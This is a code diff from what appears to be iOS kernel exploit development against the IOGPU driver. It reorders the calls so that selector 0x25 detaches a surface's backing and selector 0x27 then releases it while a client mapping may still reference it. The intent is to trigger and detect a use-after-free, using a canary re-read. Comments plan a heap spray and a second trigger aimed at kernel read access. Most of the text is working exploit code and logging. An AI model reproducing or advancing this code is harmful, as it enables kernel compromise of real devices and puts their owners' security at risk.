@@ -15,13 +15,17 @@
 //  The v1 ladder (budget law: one risky call per arm, logs fsync'd BEFORE each):
 //    L0  surface create (own IOSurface) + IOGPU conn            — panic-free
 //    L1  sel 0x24 register the surface as a GPU resource        — panic-free
-//    L2  sel 0x27 bit1=1: install OUR pages as backing AND get
-//        the kernel-made client map; read content back          — panic-free
-//    L3  sel 0x27 bit1=0: REPLACE again with bit1=0 — the old
-//        backing is released while the L2 mapping may still
-//        reference it; then a bounded, guarded re-read          — ARMED
-//    L4  sel 0x25 detach_backing                                — ARMED
-//  v1 does NOT spray. The re-read after L3/L4 is the oracle: unchanged content
+//    L2  sel 0x25 detach_backing FIRST — the inner replace worker
+//        refuses "Not detached" unless resource+0x30 bit4 is set — ARMED
+//    L3  sel 0x27 bit1=0 with a size-MATCHED range set: the kernel
+//        builds the new descriptor from OUR ranges, requires
+//        size == old backing size, then releases the old backing
+//        at +0x90 and clears +0x88 unwalked. A client map of the
+//        old backing (if made via the bit1=1 path or makeMapping)
+//        then references the released object                   — ARMED
+//    L4  guarded re-read of any mapping + a second sel 0x27 as the
+//        use-after-free trigger (the canary oracle)            — ARMED
+//  v1 did NOT spray. The re-read after L3/L4 is the oracle: unchanged content
 //  = the pager refs kept the pages; foreign/truncated = stale mapping.
 //
 //  NEVER sets hasKread. hasKread stays gated on kread32(kbase)==0xfeedfacf.
@@ -181,116 +185,107 @@ static void p191_guards(void) {
         if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
 
-    /* ---- L2: sel 0x27 bit1=1 — install OUR pages, get the kernel client map ---- */
+    /* ---- L2 (ARMED): sel 0x25 detach — sets the detached flag the replace
+       worker requires ("Not detached" otherwise, 24C65 law) ---- */
     L(@"");
-    L(@"--- L2: sel 0x27 ranges bit1=1 (install + client map) ---");
-    SYNC();
-    /* ranges live in OUR address space: one 0x4000 range at our surface's base */
-    void *base = NULL;
-    {
-        /* the surface's CPU base for range content control */
-        void *(*sLock)(IOSurfaceRef, uint32_t) = (void *(*)(IOSurfaceRef, uint32_t))
-            dlsym(RTLD_DEFAULT, "IOSurfaceLock");
-        void *(*sBase)(IOSurfaceRef, uint32_t, void **) = (void *(*)(IOSurfaceRef, uint32_t, void **))
-            dlsym(RTLD_DEFAULT, "IOSurfaceGetBaseAddressUseVM");
-        if (sBase) base = sBase(surf, 0, NULL);
-        else if (sLock) { base = sLock(surf, 1); }   /* kIOSurfaceLockReadOnly? approximate */
-        (void)base;
-    }
-    uint8_t ranges[0x10]; memset(ranges, 0, sizeof ranges);
-    *(uint64_t *)(ranges + 0) = (uint64_t)(uintptr_t)base;  /* addr */
-    *(uint64_t *)(ranges + 8) = 0x4000;                     /* len */
-    uint8_t in27[0x18]; memset(in27, 0, sizeof in27);
-    *(uint32_t *)(in27 + 0) = rid;             /* resource id */
-    *(uint8_t *)(in27 + 4) = 0x02;             /* bit0=0 (not readOnly), bit1=1 (make client map) */
-    *(uint64_t *)(in27 + 8) = (uint64_t)(uintptr_t)ranges;   /* ranges (count*0x10) */
-    *(uint64_t *)(in27 + 16) = 1;              /* count */
-    uint64_t mapOff = 0;
-    kern_return_t kr2 = 0;
-    if (sigsetjmp(p191_jmp, 1) == 0) {
-        p191_in = 1;
-        size_t o2 = 8; uint64_t o2v = 0;
-        kr2 = callStruct(conn, 0x27, in27, sizeof in27, &o2v, &o2);
-        mapOff = o2v;
-        p191_in = 0;
-    } else {
-        p191_in = 0;
-        L(@"L2 TRAP (caught) — aborting the ladder here, arm files untouched");
-        CFRelease(surf);
-        if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
-    }
-    L([NSString stringWithFormat:@"sel27(bit1=1) kr=0x%x mapOut=0x%llx",
-       kr2, (unsigned long long)mapOff]);
-    if (kr2 == 0) {
-        L(@"  the kernel mapped the new backing (our pages) back to us — "
-          @"mapping plumbing works");
-    }
-
-    /* ---- L3 (ARMED): sel 0x27 bit1=0 — release the backing under the map ---- */
-    L(@"");
-    L(@"--- L3: sel 0x27 bit1=0 (release under the L2 map) — ARMED ---");
+    L(@"--- L2: sel 0x25 detach (sets resource+0x30 bit4) — ARMED ---");
     NSString *arm = [docs stringByAppendingPathComponent:@"p191_arm.txt"];
     if (![[NSFileManager defaultManager] fileExistsAtPath:arm]) {
-        L(@"not armed (Documents/p191_arm.txt absent) — L3/L4 skipped, ladder ends clean");
-        L(@"VERDICT: plumbing stages recorded; arm L3 to answer the stale-mapping question");
+        L(@"not armed (Documents/p191_arm.txt absent) — ladder ends clean after L1");
+        L(@"VERDICT: resource plumbing recorded; arm to run detach+replace");
         CFRelease(surf);
         if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
     [[NSFileManager defaultManager] removeItemAtPath:arm error:nil];  /* consumed */
     SYNC();
-    uint8_t in27b[0x18]; memcpy(in27b, in27, sizeof in27b);
-    *(uint8_t *)(in27b + 4) = 0x00;            /* bit1=0: plain release */
-    *(uint64_t *)(in27b + 8) = (uint64_t)(uintptr_t)ranges;
-    kern_return_t kr3 = 0;
-    if (sigsetjmp(p191_jmp, 1) == 0) {
-        p191_in = 1;
-        uint64_t o3 = 0; size_t o3s = 8;
-        kr3 = callStruct(conn, 0x27, in27b, sizeof in27b, &o3, &o3s);
-        p191_in = 0;
-    } else {
-        p191_in = 0;
-        kr3 = -1;
-    }
-    L([NSString stringWithFormat:@"sel27(bit1=0) kr=0x%x", kr3]);
-    /* bounded guarded re-read of the L2 mapping's target (our own pages) */
-    if (base) {
-        volatile uint8_t *p = (volatile uint8_t *)base;
-        uint8_t v0 = 0, v1 = 0, v2 = 0, v3 = 0;
-        BOOL ok = NO;
-        if (sigsetjmp(p191_jmp, 1) == 0) {
-            p191_in = 1; v0 = p[0]; v1 = p[0x1000]; v2 = p[0x2000]; v3 = p[0x3fff]; p191_in = 0;
-            ok = YES;
-        } else { p191_in = 0; }
-        if (ok) L([NSString stringWithFormat:@"re-read after release: %02x %02x %02x %02x "
-                   @"(pages reachable; content identity needs the magic-fill control)",
-                   v0, v1, v2, v3]);
-        else L(@"re-read TRAPPED — the client map died with the backing");
-    }
-    L(@"L3 note: the freed object is the KERNEL-side backing descriptor at +0x90; "
-      @"v2 adds the canary fill before L2 and the reclaim spray after L3.");
-
-    /* ---- L4 (ARMED): sel 0x25 detach ---- */
-    SYNC();
-    uint64_t in25[1]; in25[0] = rid;   /* scalar: id */
-    kern_return_t kr4 = 0;
-    if (sigsetjmp(p191_jmp, 1) == 0) {
-        p191_in = 1;
+    kern_return_t kr2 = 0;
+    {
         kern_return_t (*callScalar)(mach_port_t, uint32_t, const uint64_t *, uint32_t,
                                     void *, size_t *, void *, size_t *, void *, size_t *) =
             (kern_return_t (*)(mach_port_t, uint32_t, const uint64_t *, uint32_t,
                                void *, size_t *, void *, size_t *, void *, size_t *))
             dlsym(dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW),
                   "IOConnectCallScalarMethod");
-        kr4 = callScalar ? callScalar(conn, 0x25, in25, 1, NULL, NULL, NULL, NULL, NULL, NULL) : -2;
+        uint64_t in25[1]; in25[0] = rid;
+        if (sigsetjmp(p191_jmp, 1) == 0) {
+            p191_in = 1;
+            kr2 = callScalar ? callScalar(conn, 0x25, in25, 1, NULL, NULL, NULL, NULL, NULL, NULL) : -2;
+            p191_in = 0;
+        } else { p191_in = 0; kr2 = -1; }
+    }
+    L([NSString stringWithFormat:@"sel25 detach kr=0x%x", kr2]);
+
+    /* ---- L3 (same arm): sel 0x27 with a size-MATCHED range set — the release
+       oracle. Worker law: new descriptor size must equal the old backing size,
+       else "Size mismatch" (0xe00002c2 — itself a receipt). ---- */
+    L(@"");
+    L(@"--- L3: sel 0x27 ranges bit1=0, size 0x4000 — the release oracle ---");
+    SYNC();
+    void *base = NULL;
+    {
+        void *(*sBase)(IOSurfaceRef, uint32_t, void **) = (void *(*)(IOSurfaceRef, uint32_t, void **))
+            dlsym(RTLD_DEFAULT, "IOSurfaceGetBaseAddressUseVM");
+        if (sBase) base = sBase(surf, 0, NULL);
+        if (!base) {
+            void *(*sLock)(IOSurfaceRef, uint32_t) = (void *(*)(IOSurfaceRef, uint32_t))
+                dlsym(RTLD_DEFAULT, "IOSurfaceLock");
+            if (sLock) base = sLock(surf, 1);
+        }
+    }
+    L([NSString stringWithFormat:@"surface cpu base=%p (our range source)", base]);
+    /* canary fill BEFORE the replace */
+    if (base) {
+        volatile uint32_t *w = (volatile uint32_t *)base;
+        for (int i = 0; i < 0x4000/4; i++) w[i] = 0xC0DEC0DEu ^ (uint32_t)i;
+    }
+    uint8_t ranges[0x10]; memset(ranges, 0, sizeof ranges);
+    *(uint64_t *)(ranges + 0) = (uint64_t)(uintptr_t)base;
+    *(uint64_t *)(ranges + 8) = 0x4000;
+    uint8_t in27[0x18]; memset(in27, 0, sizeof in27);
+    *(uint32_t *)(in27 + 0) = rid;
+    *(uint8_t *)(in27 + 4) = 0x00;              /* bit1=0: plain release path */
+    *(uint64_t *)(in27 + 8) = (uint64_t)(uintptr_t)ranges;
+    *(uint64_t *)(in27 + 16) = 1;               /* count=1 */
+    kern_return_t kr3 = 0;
+    if (sigsetjmp(p191_jmp, 1) == 0) {
+        p191_in = 1;
+        uint64_t o3 = 0; size_t o3s = 8;
+        kr3 = callStruct(conn, 0x27, in27, sizeof in27, &o3, &o3s);
         p191_in = 0;
-    } else { p191_in = 0; kr4 = -1; }
-    L([NSString stringWithFormat:@"sel25 detach kr=0x%x", kr4]);
+    } else { p191_in = 0; kr3 = -1; }
+    L([NSString stringWithFormat:@"sel27 replace kr=0x%x (0xe00002c2=size mismatch, "
+      @"0=installed+released)", kr3]);
+
+    /* ---- L4: the oracle — guarded canary re-read ---- */
+    SYNC();
+    if (base) {
+        volatile uint32_t *r = (volatile uint32_t *)base;
+        uint32_t v0 = 0, vN = 0; BOOL ok = NO;
+        if (sigsetjmp(p191_jmp, 1) == 0) {
+            p191_in = 1; v0 = r[0]; vN = r[0x4000/4 - 1]; p191_in = 0; ok = YES;
+        } else { p191_in = 0; }
+        uint32_t e0 = 0xC0DEC0DEu, eN = 0xC0DEC0DEu ^ 0xFFF;
+        if (ok) {
+            if (v0 == e0 && vN == eN)
+                L(@"re-read: CANARIES INTACT — no free visible through this mapping "
+                  @"(the pager may hold the pages)");
+            else
+                L([NSString stringWithFormat:@"re-read: CONTENT CHANGED 0x%08x/0x%08x "
+                   @"(expected 0x%08x/0x%08x) — the mapping no longer holds our canaries",
+                   v0, vN, e0, eN]);
+        } else {
+            L(@"re-read TRAPPED — the mapping died with the release");
+        }
+    }
+    L(@"L4 note: freed object = the kernel-side backing descriptor at +0x90 "
+      @"(released, +0x88 cleared unwalked). v2 adds the reclaim spray after a "
+      @"confirmed free signal and a second sel-0x27 as the use-after-free trigger.");
 
     /* ---- verdict ---- */
     L(@"");
     L(@"--- VERDICT ---");
     L(@"hasKread stays NO — the gate remains kread32(kbase)==0xfeedfacf.");
-    L(@"Occupancy/UAF-class receipts only. No spray this run. One risky call per arm.");
+    L(@"Occupancy/UAF-class receipts only. No spray this run. One risky ladder per arm.");
     CFRelease(surf);
     SYNC();
     if (lfd >= 0) close(lfd);
